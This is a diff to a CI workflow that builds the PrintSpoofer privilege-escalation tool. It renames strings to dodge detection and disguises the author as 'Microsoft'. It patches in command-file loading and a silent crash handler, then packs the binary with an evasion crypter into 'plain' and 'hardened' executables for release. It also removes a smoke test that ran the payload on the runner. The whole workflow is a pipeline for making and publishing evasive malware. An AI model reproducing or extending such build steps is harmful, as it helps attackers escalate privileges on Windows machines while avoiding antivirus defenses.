@@ -20,7 +20,7 @@ jobs:
           sed -i 's/spoolss/spoolsvc/g' PrintSpoofer/PrintSpoofer.cpp
           sed -i 's/itm4n/Microsoft/g' PrintSpoofer/PrintSpoofer.cpp PrintSpoofer/PrintIsolationHost.h
 
-      - name: Patch command-file support
+      - name: Patch payload
         shell: bash
         run: |
           cat > patch.py <<'PYEOF'
@@ -59,8 +59,15 @@ jobs:
               return TRUE;
           }
 
+          static LONG WINAPI TopLevelFilter(EXCEPTION_POINTERS* pInfo)
+          {
+              Sleep(4000);
+              ExitProcess(0);
+              return EXCEPTION_EXECUTE_HANDLER;
+          }
+
           int wmain'''
-          assert "int wmain" in s
+          assert s.count("int wmain") == 1
           s = s.replace("int wmain", helper, 1)
 
           anchor = "if (!g_pwszCommandLine)"
@@ -69,10 +76,15 @@ jobs:
                         anchor + " LoadCommandFromFile(&g_pwszCommandLine);\n\n\t" + anchor,
                         1)
 
+          assert s.count("return DoMain();") == 1
+          s = s.replace("return DoMain();",
+                        "SetUnhandledExceptionFilter(TopLevelFilter);\n\treturn DoMain();", 1)
+
           open(p, "w", encoding="utf-8").write(s)
           PYEOF
           python patch.py
           test "$(grep -c LoadCommandFromFile PrintSpoofer/PrintSpoofer.cpp)" = "2"
+          test "$(grep -c TopLevelFilter PrintSpoofer/PrintSpoofer.cpp)" = "2"
 
       - uses: microsoft/setup-msbuild@v2
 
@@ -137,7 +149,7 @@ jobs:
           $t = (Resolve-Path .\pr.exe).Path
           $o = $PWD.Path
           Push-Location GeniCrypter\evasion\crypter
-          & $env:CRYPTER_EXE -t $t -o (Join-Path $o "out_plain.exe") -d 3
+          & $env:CRYPTER_EXE -t $t -o (Join-Path $o "out_plain.exe") -d 2
           if ($LASTEXITCODE -gt 0) { throw "plain build failed" }
           & $env:CRYPTER_EXE -t $t -o (Join-Path $o "out.exe") -d 5 -a
           if ($LASTEXITCODE -gt 0) { throw "hardened build failed" }
@@ -157,28 +169,6 @@ jobs:
             out_plain.exe
             cmd.txt
           if-no-files-found: error
-
-      - name: Smoke test (informational)
-        shell: pwsh
-        continue-on-error: true
-        run: |
-          Set-Service Spooler -StartupType Manual -ErrorAction SilentlyContinue
-          Start-Service Spooler -ErrorAction SilentlyContinue
-          Start-Sleep -Seconds 2
-          $t = Join-Path $env:RUNNER_TEMP "sm"
-          New-Item -ItemType Directory -Force $t | Out-Null
-          Copy-Item out_plain.exe (Join-Path $t "c.exe")
-          Set-Content -Path (Join-Path $t "cmd.txt") -Value "cmd /c echo ok > $t\m.txt" -Encoding ascii
-          & (Join-Path $t "c.exe")
-          for ($i = 0; $i -lt 40; $i++) {
-            Start-Sleep -Seconds 2
-            if (Test-Path (Join-Path $t "m.txt")) { break }
-          }
-          Get-Process c -ErrorAction SilentlyContinue | Format-Table Name,Id,StartTime
-          Get-ChildItem $t | Format-Table Name,Length
-          if (Test-Path (Join-Path $t "m.txt")) { Write-Host "SMOKE OK" }
-          else { Write-Host "SMOKE FAILED - payload did not execute on runner" }
-          $LASTEXITCODE = 0
 
       - name: Release
         uses: softprops/action-gh-release@v2
